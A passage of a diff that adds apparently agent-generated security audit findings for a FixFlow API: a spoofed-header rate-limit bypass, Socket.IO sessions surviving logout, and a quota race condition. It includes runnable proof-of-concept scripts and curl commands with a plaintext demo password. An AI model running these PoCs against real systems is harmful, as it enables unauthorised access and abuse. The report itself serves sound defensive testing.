Express's proxy resolution does not reset the bucket, which isolates the cause to `X-Forwarded-For`:\n\n```http\nPOST /api/v1/demo/sandbox HTTP/1.1\nForwarded: for=192.0.2.55\n\nHTTP/1.1 429 Too Many Requests\n```",
+    "assumptions": "Assumes the API port is reachable by the attacker without an intermediary that overwrites `X-Forwarded-For`. On this deployment the API answers directly on its published port and demonstrably honours a caller-supplied value; when every request arrives through a proxy that sets (rather than appends to) the header, the bypass is not available.",
+    "counterevidence": "The limiter is not missing and is not misconfigured: three per hour is consumed correctly, `429` is returned with `Retry-After`, and a Redis outage fails closed. The only way past it is the address derivation, and that derivation is legitimate behind a proxy. What makes it exploitable here is that the API is also directly reachable: a request that bypasses the proxy makes its own address authoritative. I verified the tenant really is created rather than merely returning `201` — the two responses carry distinct tenant ids, slugs and login addresses, and one of those sessions was used to list its own property successfully. Gating the route behind `DEMO_MODE` also neutralises it: with the flag off the route answers `404`, so the finding is specific to deployments that run the demo with the API port exposed.",
+    "confidence": "high",
+    "confidence_rationale": "Live reproduction against the running deployment: two tenants created with spoofed addresses while the honest address was being refused.",
+    "severity_change_conditions": "Evidence that the API is only reachable through a proxy that overwrites `X-Forwarded-For` (rather than appending to or forwarding the caller's value) would drop this to low/informational, because the address would no longer be caller-controlled.",
+    "fix_effort": "low",
+    "cvss": 5.3,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "N",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "N",
+      "integrity": "N",
+      "availability": "L"
+    },
+    "endpoint": "/api/v1/demo/sandbox",
+    "method": "POST",
+    "cwe": "CWE-348",
+    "http_exchange_ids": [
+      "3127",
+      "3133",
+      "3134",
+      "3136"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "3d740480",
+    "agent_name": "Business Logic & Demo",
+    "code_locations": [
+      {
+        "file": "apps/api/src/modules/demo/routes.ts",
+        "start_line": 44,
+        "end_line": 44,
+        "snippet": "    const sandbox = await service.create(req.ip ?? 'unknown');",
+        "label": "The caller's address, as reported by Express, is the only identity used for the budget"
+      },
+      {
+        "file": "apps/api/src/modules/demo/service.ts",
+        "start_line": 76,
+        "end_line": 79,
+        "snippet": "    if (this.limiter !== undefined) {\n      await this.limiter.consume(`sandbox-create|${attemptKey}`);\n    }",
+        "label": "That address becomes the rate-limit key"
+      },
+      {
+        "file": "apps/api/src/app.ts",
+        "start_line": 84,
+        "end_line": 89,
+        "snippet": "  if (trustProxy > 0) {\n    // The hop count, not `1` and not `true`: `app.set('trust proxy', 1)` would\n    // still trust the leftmost client-supplied header when two proxies are in\n    // front, and `true` trusts all of them.\n    app.set('trust proxy', trustProxy);",
+        "label": "req.ip is derived from X-Forwarded-For whenever a proxy hop count is configured"
+      },
+      {
+        "file": "apps/api/src/server.ts",
+        "start_line": 92,
+        "end_line": 93,
+        "snippet": "const SANDBOX_CREATE_LIMIT = 3;\nconst SANDBOX_WINDOW_MS = 60 * 60 * 1000;",
+        "label": "The budget itself (three per hour), which is correct but keyed on that value"
+      }
+    ],
+    "update_history": [
+      {
+        "timestamp": "2026-12-07 07:02:03 UTC",
+        "fields": [
+          "code_locations"
+        ],
+        "reason": "Attaching the root-cause code locations: the address derivation (trust proxy) feeding the per-address limiter key on the public sandbox route.",
+        "agent_id": "3d740480",
+        "agent_name": "Business Logic & Demo"
+      }
+    ],
+    "updated_at": "2026-12-07 07:02:03 UTC"
+  },
+  {
+    "id": "vuln-0004",
+    "title": "Socket.IO connections survive logout and keep tenant realtime access",
+    "severity": "low",
+    "timestamp": "2026-12-07 06:49:50 UTC",
+    "description": "Signing out of FixFlow destroys the Redis session but never closes Socket.IO connections opened with that session. A connection established before logout stays authenticated, keeps its tenant staff room and can keep subscribing to request rooms, receiving tenant realtime events after the session is gone. A ticket presented after the logout is correctly refused, so only already-open connections are affected.",
+    "impact": "A revoked session retains live realtime access to its tenant. After sign-out the connection remains in `org:<tenantId>`, `member:<tenantId>:<membershipId>` and, for staff, `staff:<tenantId>`, and it can continue to authorise new `request.subscribe` calls from the permission set captured at handshake. Consequences: on a shared or kiosk browser where the user signs out in one tab, other tabs of the same browser keep receiving the tenant's event feed and can keep subscribing to requests; a session ended by silent expiry behaves the same way because liveness is only checked at handshake; and a revoked session's holder keeps observing request creation, comment and notification identifiers for the tenant. The exposed data is identifiers (request/comment/notification ids, request codes, requester membership ids), not message bodies, and REST access with the same cookie is correctly refused, which limits severity.",
+    "target": "http://host.docker.internal:4000",
+    "technical_analysis": "The socket layer authenticates once, in the namespace middleware, and then trusts the resulting principal for the life of the connection.\n\n- `apps/api/src/realtime/socket-server.ts:114-147` is the only authentication point. It consumes the single-use ticket, checks `isSessionLive(claims.sessionId)` once (line 133), attaches the principal and calls `next()`. Nothing after that re-checks the session.\n- `apps/api/src/realtime/socket-server.ts:149-154` joins the connection to `user:`, `org:<tenantId>`, `member:` and (for staff) `staff:` rooms from the ticket claims.\n- `apps/api/src/realtime/socket-server.ts:156-178` authorises `request.subscribe` with `canViewRequest(principal, requestId)` using the same cached principal, so it keeps granting subscriptions after the session is gone.\n- `apps/api/src/modules/auth/service.ts:500-503` — `logout` calls `sessions.destroy(sessionId)` and returns. It does not call `realtime.evictUser`.\n- `apps/api/src/realtime/socket-server.ts:211-222` shows the eviction primitive exists and that all of a user's sockets are disconnected by it. It is invoked from password reset (`apps/api/src/modules/auth/service.ts:768`), membership removal/suspend/role change (`apps/api/src/modules/memberships/service.ts:726, 855, 908`, `apps/api/src/modules/roles/service.ts:291`) and organization deletion (`apps/api/src/modules/organizations/settings.ts:225`). Sign-out is the only session-destroying path that omits it, which is what makes this an oversight rather than a documented design choice.\n\nThe same gap covers natural session expiry: sessions disappear from Redis on TTL, but a connected socket is never re-validated, so the event feed continues after expiry just as it does after sign-out.",
+    "poc_description": "1. Sign in as a normal staff member of the tenant and request a realtime ticket (`POST /api/v1/realtime/ticket`), capturing the `ff_session` cookie.\n2. Open a Socket.IO connection to `/socket.io` over WebSocket, passing the ticket in the handshake `auth` object; the connection is accepted and joins the tenant rooms.\n3. Call `POST /api/v1/auth/logout` with the same cookie. The server answers `204` and the session is destroyed.\n4. Confirm the session is gone: `GET /api/v1/auth/me` returns `401 SESSION_EXPIRED`, and a fresh `POST /api/v1/realtime/ticket` returns `401`.\n5. On the still-open socket, emit `request.subscribe` with a request id from the tenant; the server answers `{\"ok\":true}` using the principal captured at handshake.\n6. As another member of the same tenant, create a comment on that request.\n7. Observe the `comment.created` event arriving on the socket that belongs to the signed-out session.",
+    "poc_script_code": "```javascript\n// socket-repro.mjs  — run with: node socket-repro.mjs <ticket> <cookieHeader>\nimport { io } from 'socket.io-client';\n\nconst API = 'http://host.docker.internal:4000';\nconst [ticket, cookie] = process.argv.slice(2);\n\nconst socket = io(API, {\n  path: '/socket.io',\n  transports: ['websocket'],\n  reconnection: false,\n  auth: { ticket },\n});\n\nsocket.on('connect', async () => {\n  console.log('connected as session socket', socket.id);\n\n  const res = await fetch(API + '/api/v1/auth/logout', {\n    method: 'POST',\n    headers: { cookie },\n  });\n  console.log('logout ->', res.status);\n\n  const me = await fetch(API + '/api/v1/auth/me', { headers: { cookie } });\n  console.log('me after logout ->', me.status);\n\n  socket.emit(\n    'request.subscribe',\n    { requestId: '01a24b88-8772-7e7e-bc9c-4ab9912a15cb' },\n    (ack) => console.log('subscribe ack after logout ->', JSON.stringify(ack)),\n  );\n});\n\nsocket.onAny((event, payload) => console.log('event', event, JSON.stringify(payload)));\nsetTimeout(() => socket.close(), 30000);\n```\n\n```bash\n# 1. login and mint a ticket (cookie jar)\ncurl -s -c jar -X POST http://host.docker.internal:4000/api/v1/auth/login \\\n  -H 'content-type: application/json' \\\n  --data '{\"email\":\"tech2@nile.demo\",\"password\":\"FixFlow!Demo2026\"}'\nTICKET=$(curl -s -b jar -X POST http://host.docker.internal:4000/api/v1/realtime/ticket \\\n  | python3 -c 'import sys,json;print(json.load(sys.stdin)[\"ticket\"])')\n# 2. connect, log out, subscribe from the dead session\nnode socket-repro.mjs \"$TICKET\" \"ff_session=$(grep ff_session jar | awk '{print $7}')\"\n# 3. while it runs, create a comment as another tenant member to observe delivery\ncurl -s -b admin.jar -X POST \\\n  'http://host.docker.internal:4000/api/v1/organizations/018f0000-0000-7000-8000-000000000001/maintenance-requests/01a24b88-8772-7e7e-bc9c-4ab9912a15cb/comments' \\\n  -H 'content-type: application/json' --data '{\"body\":\"after logout\",\"visibility\":\"public\"}'\n```",
+    "remediation_steps": "1. Make sign-out close the realtime channel as well: after the session record is destroyed, call the realtime emitter's user eviction (the same call password reset, membership removal and suspension already make) so every socket opened from that session is disconnected. Evicting by user is the simplest correct fix, because all of a user's sockets derive from sessions the sign-out is meant to end.\n2. Bind the socket to its session so revocation cannot be bypassed by another route: keep the session id in `socket.data` and re-check liveness before authorising `request.subscribe` (and on a bounded interval or heartbeat), disconnecting the socket when the session is gone. This also covers silent session expiry, which never calls any revocation code.\n3. Treat the permission set captured at handshake as short-lived: re-resolve membership on the same cadence, so a demoted or suspended member cannot keep a staff room through a connection that was never closed.\n4. Add a regression test that logs out while a socket is connected and asserts both the disconnect and that a subsequent `request.subscribe` is refused.",
+    "evidence": "Socket log (client timestamps, same run as the linked proxy exchanges):\n\n```text\n2026-12-07T06:46:51.320Z connected id=rt1cEDcu3KCJ9TQtAAAA\n2026-12-07T06:46:51.399Z POST /api/v1/auth/logout -> 204   (session destroyed)\n2026-12-07T06:46:51.638Z ack request.subscribe -> {\"ok\":true,\"requestId\":\"01a24b88-8772-7e7e-bc9c-4ab9912a15cb\"}\n2026-12-07T06:46:53.528Z GET /api/v1/auth/me -> 401 SESSION_EXPIRED\n2026-12-07T06:46:53.692Z comment created on the subscribed request -> 201\n2026-12-07T06:46:54.338Z event comment.created {\"tenantId\":\"018f0000-0000-7000-8000-000000000001\",\"requestId\":\"01a24b88-8772-7e7e-bc9c-4ab9912a15cb\",\"commentId\":\"01a24f41-5fbb-77fc-8620-073a196ba704\",\"visibility\":\"public\",\"requesterMemberId\":\"018f0000-0000-7000-8002-000000000105\"}\n```\n\nControls from the same session: `POST /realtime/ticket` with the destroyed cookie returns `401` (no new connection can be made), anonymous, random, empty, replayed and 62-second-expired tickets all fail the handshake with `UNAUTHORIZED`, and a cross-tenant connection received none of the tenant's events.",
+    "assumptions": "The attacker holds an established Socket.IO connection that was authenticated with a legitimate ticket (an ordinary authenticated member of the tenant). The victim's session is then revoked by signing out, or simply expires, without the socket being closed. Requires the tenant to have more than one user or the victim to hold a socket at revocation time.",
+    "counterevidence": "Checked the constraints that would neutralise this: (1) Outbound events carry identifiers only, not comment or request bodies, so the residual exposure is metadata and the ability to keep subscribing, not bulk content. (2) The first-party web client performs a full page navigation on sign-out, which disconnects that tab's socket, so the browser flow someone explicitly clicks looks correct — but other tabs of the same browser keep their own connections, and any non-browser client is unaffected. (3) Revocation is not broken everywhere: a ticket minted before logout but redeemed afterwards is refused with `UNAUTHORIZED` (verified), and password reset, membership removal and suspension do call `evictUser`. (4) The gap only opens for connections established before the revocation, which is why attack complexity is rated high. None of these removes the defect: the server never re-validates the session behind an open socket, so a revoked session keeps tenant-wide realtime visibility until the client chooses to disconnect.",
+    "confidence": "high",
+    "confidence_rationale": "The behaviour was reproduced end to end against the running stack and recorded with timestamps: socket connected, REST session destroyed (logout 204), REST and ticket issuance refused (401), the socket still acknowledged a new request-room subscription and received a comment event raised after logout.",
+    "severity_change_conditions": "If realtime payloads carried message content (comment bodies, request descriptions, invoice amounts) rather than identifiers, or if a revoked socket could still read tenant data through the socket itself, this would move to high. If the product's threat model explicitly excludes socket revocation on sign-out, the impact narrative would drop to informational while the control gap remains.",
+    "fix_effort": "low",
+    "cvss": 3.1,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "H",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "L",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/socket.io and POST /api/v1/auth/logout",
+    "method": "WEBSOCKET / POST",
+    "cwe": "CWE-613",
+    "code_locations": [
+      {
+        "file": "apps/api/src/modules/auth/service.ts",
+        "start_line": 500,
+        "end_line": 503,
+        "snippet": "  async logout(sessionId: string | null): Promise<void> {\n    if (sessionId === null) return;\n    await this.sessions.destroy(sessionId);\n  }",
+        "label": "Revocation path: logout destroys the session only, never evicts sockets"
+      },
+      {
+        "file": "apps/api/src/realtime/socket-server.ts",
+        "start_line": 130,
+        "end_line": 139,
+        "snippet": "        if (!(await options.isSessionLive(claims.sessionId))) {\n          next(new Error('UNAUTHORIZED'));\n          return;\n        }\n\n        socket.data['principal'] = principalFromClaims(claims);\n        next();",
+        "label": "Session liveness is checked only during the handshake"
+      },
+      {
+        "file": "apps/api/src/realtime/socket-server.ts",
+        "start_line": 156,
+        "end_line": 178,
+        "snippet": "    socket.on('request.subscribe', (payload: unknown, ack: unknown) => {",
+        "label": "Subscription authorisation reuses the cached principal; no session re-check"
+      },
+      {
+        "file": "apps/api/src/realtime/socket-server.ts",
+        "start_line": 211,
+        "end_line": 222,
+        "snippet": "    evictUser(userId) {",
+        "label": "evictUser exists but is not called by logout (it is called by password reset, suspension and removal)"
+      }
+    ],
+    "http_exchange_ids": [
+      "5318",
+      "5319",
+      "5320",
+      "5321"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "e7845b88",
+    "agent_name": "Realtime Socket Auth"
+  },
+  {
+    "id": "vuln-0005",
+    "title": "Demo request allowance bypassed with parallel request creation",
+    "severity": "medium",
+    "timestamp": "2026-12-07 06:56:09 UTC",
+    "description": "A demo sandbox may create at most 25 maintenance requests, but the allowance is enforced with a count read followed by an insert inside the same transaction. Five requests issued simultaneously all observe the same pre-limit count and all succeed, leaving 29 rows in a workspace whose stated allowance is 25.",
+    "impact": "A sandbox visitor can exceed the allowance that exists to stop the demo host being used as a free request factory. Bounded by the per-member create limiter to a handful of rows per burst, but the sandbox invariant is defeated reliably. No tenant boundary is crossed; the only rows created are the caller's own.",
+    "target": "http://host.docker.internal:4000",
+    "technical_analysis": "The allowance is a count over the tenant's maintenance request rows compared with the configured value, immediately followed by the insert in the same transaction. Sharing a transaction does not make the count exclusive: under READ COMMITTED the count sees only rows committed before the statement, takes no lock that blocks a concurrent insert of a new row, and nothing unique is inserted, so no two inserts conflict. Five parallel transactions each read 24, each conclude 24 is below 25, and all five insert and commit, leaving the workspace above its allowance.\n\nThe overshoot is bounded by how many parallel requests fit in the per-member creation limiter window (five), because once the count is above the allowance every later call is refused.",
+    "poc_description": "1. Obtain a sandbox and sign in with the returned credentials.\n2. Create maintenance requests in groups of five until the workspace holds exactly 24 rows.\n3. Fire five creates simultaneously with a shared start barrier.\n4. All five return 201; a subsequent listing returns 29 rows.\n5. A later sequential create, after the rate-limit window resets, returns 429 with DEMO_QUOTA_EXCEEDED.",
+    "poc_script_code": "```python\nimport threading, requests\n\nBASE = \"http://host.docker.internal:4000/api/v1\"\nORG = \"sandbox tenant id\"\nH = {\"Cookie\": \"ff_session=REDACTED\", \"Content-Type\": \"application/json\"}\nbody = {\"title\": \"quota race\", \"propertyId\": \"PROP\", \"categoryId\": \"CAT\"}\nbarrier, out = threading.Barrier(5), [None] * 5\n\n\ndef fire(i):\n    barrier.wait()\n    r = requests.post(BASE + \"/organizations/\" + ORG + \"/maintenance-requests\",\n                      headers=H, json=body, timeout=40)\n    out[i] = r.status_code\n\n\nthreads = [threading.Thread(target=fire, args=(i,)) for i in range(5)]\nfor t in threads:\n    t.start()\nfor t in threads:\n    t.join()\nprint(out)  # five 201s\n```",
+    "remediation_steps": "Perform the count and the insert as one atomic operation: check and increment a per-organization counter in a single statement, or take a lock on the tenant row around the count and the insert, or enforce the ceiling in the database with a trigger or constraint so a 26th row cannot commit. The mechanism must hold for parallel transactions at the boundary, not only sequentially. Update the code comment so it no longer claims an atomicity the implementation does not provide.",
+    "evidence": "From a sandbox at exactly 24 rows, five parallel creates all returned 201 (request codes REQ-000025 to REQ-000029) and the workspace then listed 29 rows. A sequential create afterwards returned 429 with code DEMO_QUOTA_EXCEEDED.\n\n```http\nPOST /api/v1/organizations/01a24f1d-5143-761d-8c4e-130e5ffd07f2/maintenance-requests\n\nHTTP/1.1 201 Created  {\"request\":{\"code\":\"REQ-000025\"}}\nHTTP/1.1 201 Created  {\"request\":{\"code\":\"REQ-000026\"}}\nHTTP/1.1 201 Created  {\"request\":{\"code\":\"REQ-000027\"}}\nHTTP/1.1 201 Created  {\"request\":{\"code\":\"REQ-000028\"}}\nHTTP/1.1 201 Created  {\"request\":{\"code\":\"REQ-000029\"}}\n\nGET .../maintenance-requests?limit=100\nHTTP/1.1 200 OK  {\"data\":[ 29 entries ],\"nextCursor\":null}\n\nPOST .../maintenance-requests   (sequential, next window)\nHTTP/1.1 429 Too Many Requests\n{\"error\":{\"code\":\"DEMO_QUOTA_EXCEEDED\",\"message\":\"This demo workspace has used its 25 requests.\"}}\n```",
+    "assumptions": "Requires a sandbox holding 24 requests plus five parallel creates inside one rate-limit window; the per-member create limiter allows five calls per minute, so the overshoot is bounded to a handful of rows per burst.",
+    "counterevidence": "The quota works sequentially, so the control exists and the defect is its non-atomic enforcement rather than a missing limit; a role that could not create requests at all would make this moot, and the sandbox owner is an administrator of their own tenant. The per-member create limiter caps one burst at five calls, which bounds the overshoot. I checked whether a different counting rule could explain the result and ruled it out: the check counts every row for the tenant, including cancelled ones, so no soft-delete path inflates the allowance.",
+    "confidence": "high",
+    "confidence_rationale": "Reproduced live: five parallel creates from a tenant at 24 rows were all accepted, leaving 29 rows, while a later sequential create was refused with the quota error.",
+    "severity_change_conditions": "Evidence that the deployment enforces the allowance through a database constraint or a locked counter would rule this out entirely; conversely, confirmation that the demo host has no deployment-wide creation cap would raise the impact, because quota overruns would then compound across tenants rather than being absorbed by the per-member limiter.",
+    "fix_effort": "low",
+    "cvss": 4.3,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "N",
+      "integrity": "N",
+      "availability": "L"
+    },
+    "endpoint": "/api/v1/organizations/{organizationId}/maintenance-requests",
+    "cwe": "CWE-362",
+    "http_exchange_ids": [
+      "5298",
+      "5299",
+      "5300",
+      "5301",
+      "5302",
+      "5305"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "3d740480",
+    "agent_name": "Business Logic & Demo",
+    "code_locations": [
+      {
+        "file": "apps/api/src/modules/maintenance/service.ts",
+        "start_line": 233,
+        "end_line": 246,
+        "snippet": "      if (this.requestQuota !== undefined) {\n        const [row] = await tx\n          .select({ value: sql<number>`count(*)::int` })\n          .from(maintenanceRequests)\n          .where(eq(maintenanceRequests.tenantId, scope.tenantId));\n\n        if ((row?.value ?? 0) >= this.requestQuota) {\n          throw AppError.fromCode(\n            'DEMO_QUOTA_EXCEEDED',\n            `This demo workspace has used its ${this.requestQuota} requests.`,\n          );\n        }\n      }",
+        "label": "Non-atomic allowance check: count(*) is read, then the insert follows, in the same transaction with no lock"
+      },
+      {
+        "file": "apps/api/src/server.ts",
+        "start_line": 222,
+        "end_line": 223,
+        "snippet": "    // Sandbox only: a demo tenant has an allowance, a real one does not (Q100).\n    ...(env.DEMO_MODE ? { requestQuota: env.SANDBOX_REQUEST_QUOTA } : {}),",
+        "label": "The allowance is wired in from deployment config whenever demo mode is on"
+      },
+      {
+        "file": "apps/api/src/lib/rate-limiter.ts",
+        "start_line": 100,
+        "end_line": 120,
+        "snippet": "  async consume(identifier: string): Promise<RateLimitDecision> {",
+        "label": "The only other bound on creation is the per-member limiter (5/minute), which limits the size of one burst"
+      }
+    ],
+    "update_history": [
+      {
+        "timestamp": "2026-12-07 07:01:47 UTC",
+        "fields": [
+          "code_locations"
+        ],
+        "reason": "Attaching the root-cause code locations (the non-atomic count-then-insert and its wiring) so the finding points at the line to fix.",
+        "agent_id": "3d740480",
+        "agent_name": "Business Logic & Demo"
+      }
+    ],
+    "updated_at": "2026-12-07 07:01:47 UTC"
+  }
+]
